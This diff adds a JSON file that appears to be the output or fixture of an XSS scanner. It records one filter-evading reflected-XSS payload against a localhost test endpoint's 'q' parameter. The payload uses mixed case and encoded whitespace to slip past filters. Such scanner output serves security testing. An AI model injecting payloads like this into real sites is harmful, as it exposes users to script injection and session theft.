@@ -1,0 +1,9 @@
+[
+    {
+        "url": "http://localhost:8888/xss/reflect",
+        "parameter": "q",
+        "payload": "<htMl%0aonMOUsEoVEr%09=%09a=prompt,a()//",
+        "confidence": 10,
+        "mode": "crawl"
+    }
+]
